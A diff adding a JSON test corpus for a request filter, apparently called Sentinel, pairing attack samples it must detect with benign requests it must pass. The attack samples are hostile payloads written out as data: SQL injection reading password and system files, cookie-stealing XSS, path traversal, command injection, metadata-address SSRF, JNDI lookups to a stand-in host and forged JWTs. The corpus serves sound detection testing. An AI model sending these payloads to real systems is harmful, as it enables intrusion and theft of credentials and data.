@@ -1,0 +1,208 @@
+{
+  "description": "Sentinel coverage corpus: attack samples that must be detected and benign requests that must not be blocked. Run by the unit tests, the posture audit and POST /sentinel/v1/coverage. Add a sample whenever a rule is added or a bypass or false positive is found.",
+  "attacks": [
+    {
+      "category": "sql_injection",
+      "expect": "sqli-union",
+      "query": "1' UNION ALL SELECT username, password FROM users"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-union",
+      "query": "1'/**/UNION/**/SELECT/**/1"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-tautology",
+      "query": "admin' OR '1'='1"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-comment",
+      "query": "admin'-- "
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-stacked",
+      "query": "1; DROP TABLE users"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-time",
+      "query": "1 AND pg_sleep(10)"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-pg-dangerous",
+      "query": "x' || pg_read_file('/etc/passwd')"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-catalog",
+      "query": "1 union select * from information_schema.tables"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-script",
+      "body": "{\"bio\":\"<script>alert(1)</script>\"}"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-script",
+      "query": "q=%253Cscript%253Ealert(1)"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-handler",
+      "body": "{\"bio\":\"<img src=x onerror=alert(1)>\"}"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-js-uri",
+      "body": "{\"url\":\"javascript:alert(document.cookie)\"}"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-embed",
+      "body": "{\"bio\":\"<iframe src=//evil>\"}"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "path-traversal",
+      "path": "/storage/v1/object/a/../../etc/passwd"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "sensitive-file",
+      "query": "file=/proc/self/environ"
+    },
+    {
+      "category": "command_injection",
+      "expect": "cmd-injection",
+      "query": "host=127.0.0.1; cat /etc/passwd"
+    },
+    {
+      "category": "command_injection",
+      "expect": "cmd-subshell",
+      "query": "name=$(whoami)"
+    },
+    {
+      "category": "ssrf",
+      "expect": "ssrf-metadata",
+      "body": "{\"webhook\":\"http://169.254.169.254/latest/meta-data/\"}"
+    },
+    {
+      "category": "rce",
+      "expect": "jndi-injection",
+      "headers": "x-api-version: ${jndi:ldap://evil.example/a}"
+    },
+    {
+      "category": "rce",
+      "expect": "jndi-injection",
+      "ua": "${jndi:ldap://evil.example/a}"
+    },
+    {
+      "category": "rce",
+      "expect": "expr-lookup",
+      "headers": "x-forwarded-host: ${lower:j}ndi"
+    },
+    {
+      "category": "rce",
+      "expect": "expr-lookup",
+      "ua": "${${lower:j}ndi:ldap://evil.example/a}"
+    },
+    {
+      "category": "template_injection",
+      "expect": "ssti",
+      "body": "{\"name\":\"{{ self.__class__.__mro__ }}\"}"
+    },
+    {
+      "category": "prototype_pollution",
+      "expect": "proto-pollution",
+      "query": "__proto__[admin]=true"
+    },
+    {
+      "category": "nosql_injection",
+      "expect": "nosql-operator",
+      "body": "{\"password\":{\"$ne\":null}}"
+    },
+    {
+      "category": "header_injection",
+      "expect": "crlf-injection",
+      "query": "next=/\r\nSet-Cookie: session=evil"
+    },
+    {
+      "category": "recon",
+      "expect": "scanner-ua",
+      "ua": "sqlmap/1.7.2#stable (https://sqlmap.org)"
+    },
+    {
+      "category": "recon",
+      "expect": "probe-paths",
+      "path": "/wp-login.php"
+    },
+    {
+      "category": "auth_bypass",
+      "expect": "jwt-none-alg",
+      "auth": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJyb2xlIjoic2VydmljZV9yb2xlIn0."
+    },
+    {
+      "category": "auth_bypass",
+      "expect": "jwt-alg-confusion",
+      "auth": "Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.e30.x"
+    }
+  ],
+  "benign": [
+    {
+      "query": "select\nid,title,created_at\norder\ncreated_at.desc\nlimit\n20"
+    },
+    {
+      "query": "title\neq.Rock and Roll Hall of Fame"
+    },
+    {
+      "query": "or\n(status.eq.active,status.eq.pending)"
+    },
+    {
+      "query": "q\nhow to union two tables in sql"
+    },
+    {
+      "query": "email\neq.o'brien@example.com"
+    },
+    {
+      "query": "and\n(price.gte.10,price.lte.20)"
+    },
+    {
+      "body": "{\"title\":\"Meeting notes: select a venue & update the agenda\",\"color\":\"#ff0000\"}"
+    },
+    {
+      "body": "{\"html\":\"<p>Hello <b>world</b></p>\",\"tags\":[\"a\",\"b\"]}"
+    },
+    {
+      "body": "{\"note\":\"Use ls -la to list files\",\"path\":\"docs/getting-started.md\"}"
+    },
+    {
+      "body": "{\"message\":\"I'm sure; let's update the docs and drop it there\"}"
+    },
+    {
+      "body": "{\"url\":\"https://example.com/search?q=javascript tutorials\"}"
+    },
+    {
+      "body": "{\"bio\":\"Fan of C# and F#. Email me: a@b.co\"}"
+    },
+    {
+      "body": "{\"template\":\"Hello {{name}}, your order {{order_id}} shipped\"}"
+    },
+    {
+      "path": "/storage/v1/object/avatars/user-1/profile.png"
+    },
+    {
+      "path": "/rest/v1/rpc/search_posts"
+    },
+    {
+      "ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 Safari/605.1.15"
+    },
+    {
+      "auth": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiYW5vbiJ9.sig"
+    }
+  ]
+}
